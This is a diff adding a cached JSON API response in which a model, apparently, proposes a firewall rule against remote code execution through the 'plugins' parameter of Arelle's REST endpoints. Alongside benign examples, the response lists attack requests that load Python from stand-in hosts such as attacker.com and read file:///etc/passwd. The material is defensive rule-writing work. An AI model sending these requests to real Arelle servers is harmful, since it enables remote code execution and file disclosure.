@@ -1,0 +1,113 @@
+{
+ "request_sha256": "1e3bb88e9e25a4eeca181fcc61323fb00036b7383e2ed0710f89de153278b15b",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "surface_scope": "several_routes",
+          "vuln_class": "command_injection",
+          "input_locations": [
+           "query"
+          ],
+          "invariant": "Plugin references provided via webserver query parameters must not be remote URLs.",
+          "capability": "Supply a URL to a malicious Python file through the plugins parameter, causing Arelle to download and execute arbitrary Python code.",
+          "legitimate_traffic": "Legitimate users loading local plug-in references (relative paths or absolute file paths) or other configuration options like proxy.",
+          "attacker_inputs": "/rest/configure and /rest/xbrl/... endpoints accepting plugins query parameter with a remote URL (http://, https://, file://, etc.)",
+          "methods": [
+           "GET",
+           "POST"
+          ]
+         },
+         "rules": [
+          {
+           "conditions": [
+            {
+             "target": "ARGS:plugins",
+             "operator": "rx",
+             "value": "(?i)(?:^|\\|)\\s*[+\\-~]*[a-z][a-z0-9+\\-.]*://"
+            }
+           ],
+           "more_paths": [
+            "/rest/xbrl"
+           ],
+           "rationale": "Block unauthenticated remote code execution via the plugins parameter in Arelle by rejecting remote URL references (http://, https://, file://, etc.) in ARGS:plugins on /rest/configure and validation endpoints.",
+           "methods": [
+            "GET",
+            "POST"
+           ],
+           "path": "/rest/configure",
+           "path_match": "route"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=hello_dolly"
+          },
+          {
+           "target": "/rest/xbrl/validation/xbrl?file=test.xbrl&plugins=hello_dolly|saveLoadableOIM",
+           "method": "GET"
+          },
+          {
+           "target": "/rest/configure?proxy=http://proxy.local:8080",
+           "method": "GET"
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=+https://example.com/malicious.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/xbrl/validation/xbrl?file=test.xbrl&plugins=http://attacker.com/p.py"
+          },
+          {
+           "method": "POST",
+           "target": "/rest/xbrl/open?plugins=file:///etc/passwd"
+          }
+         ]
+        },
+        "id": "call_2817968512103706930"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 16019,
+   "candidatesTokenCount": 519,
+   "totalTokenCount": 18000,
+   "cachedContentTokenCount": 12180,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 16019
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 12180
+    }
+   ],
+   "thoughtsTokenCount": 1462,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "iaISa7btEp6Axs0PlLX62Ag"
+ }
+}
